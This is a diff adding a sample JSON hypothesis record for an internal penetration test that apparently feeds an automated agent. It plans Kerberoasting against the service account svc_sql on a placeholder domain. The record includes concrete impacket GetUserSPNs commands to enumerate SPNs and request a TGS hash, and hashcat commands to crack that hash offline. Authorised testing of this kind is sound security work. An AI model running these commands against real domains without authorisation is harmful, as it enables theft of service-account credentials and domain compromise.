@@ -1,0 +1,87 @@
+{
+  "engagement_id": "sample-internal-001",
+  "engagement_type": "internal",
+  "domain": "corp.example.internal",
+  "hypotheses": [
+    {
+      "id": "HYP-INT-001",
+      "type": "kerberoast",
+      "category": "h",
+      "title": "Kerberoasting - svc_sql SPN with stale pwdLastSet (2018) likely cracks against rockyou",
+      "target": {
+        "domain": "corp.example.internal",
+        "dc_ip": "192.168.99.10",
+        "sam_account_name": "svc_sql",
+        "service_principal_names": ["MSSQLSvc/db01.corp.example.internal:1433"]
+      },
+      "confidence": 0.70,
+      "confidence_posterior": 0.82,
+      "confidence_history": [
+        {"stage": "initial", "value": 0.70, "reason": "SPN exists + low_priv user can list it via LDAP", "at": "2026-04-19T22:00:00Z"},
+        {"stage": "preflight_stage25", "delta": 0.12, "reason": "pwdLastSet=2018-03-15 → 7y stale; etype 23 (RC4) supported", "at": "2026-04-19T22:05:00Z"}
+      ],
+      "preconditions": [
+        {
+          "id": "PRE-INT-001-a",
+          "claim": "Authenticated domain user can query LDAP for SPN attribute",
+          "inference_ref": "INF-recon-ad-ldap-spn-query",
+          "required": true,
+          "verdict": "confirmed"
+        },
+        {
+          "id": "PRE-INT-001-b",
+          "claim": "Target account supports RC4-HMAC (etype 23)",
+          "inference_ref": "INF-recon-ad-msdssupportedenctypes",
+          "required": false,
+          "verdict": "confirmed",
+          "note": "AES-only accounts (etype 17/18) would force Tier 2/3 refinement; here RC4 is still allowed"
+        },
+        {
+          "id": "PRE-INT-001-c",
+          "claim": "pwdLastSet older than 1 year",
+          "inference_ref": "INF-recon-ad-pwdlastset-stale",
+          "required": false,
+          "verdict": "confirmed",
+          "note": "Confidence-boosting signal — stale password greatly increases crack probability"
+        }
+      ],
+      "preflight_verdict": "preconditions_confirmed",
+      "severity_estimate": "high",
+      "bounty_estimate": "internal-engagement (not bounty)",
+      "duplication_risk": 0.15,
+      "priority_score": 88,
+      "test_plan": {
+        "skill": "pt-infra",
+        "agent": "infra-tester-agent",
+        "setup": [
+          "Use provided low-priv test account ({LOW_PRIV_USER}) from engagement.json",
+          "Notify client before crack phase per engagement.json notification_required (Kerberoasting doesn't gate, but DCSync follow-up would)"
+        ],
+        "requests": [
+          {
+            "description": "Enumerate SPNs",
+            "tool": "impacket-GetUserSPNs",
+            "command": "GetUserSPNs.py -dc-ip 192.168.99.10 corp.example.internal/{LOW_PRIV_USER}:{LOW_PRIV_PASSWORD}",
+            "expected_signal": "signal-a (account_has_spn)"
+          },
+          {
+            "description": "Request TGS for svc_sql",
+            "tool": "impacket-GetUserSPNs",
+            "command": "GetUserSPNs.py -request-user svc_sql -outputfile tgs.hash ...",
+            "expected_signal": "signal-b (tgs_obtained, valid $krb5tgs$23$ format)"
+          },
+          {
+            "description": "Offline crack (Tier 1: rockyou + best64)",
+            "tool": "hashcat",
+            "command": "hashcat -m 13100 -a 0 tgs.hash rockyou.txt -r best64.rule",
+            "expected_signal": "signal-c (offline_crack_succeeds)",
+            "fallback_tier_2": "Generate corp-specific wordlist via cewl + OneRuleToRuleThemAll.rule"
+          }
+        ],
+        "success_criteria": "All 3 required signals true with false_positive_guards_passed; offline crack completes within engagement time budget"
+      },
+      "rationale": "svc_sql account exposes MSSQLSvc SPN. LDAP queries (low-priv user) reveal pwdLastSet from 2018, suggesting no rotation. RC4 still enabled in msDS-SupportedEncryptionTypes. Combined posterior 82% probability of successful offline crack within standard wordlist budget."
+    }
+  ],
+  "updated_at": "2026-04-19T22:05:00Z"
+}
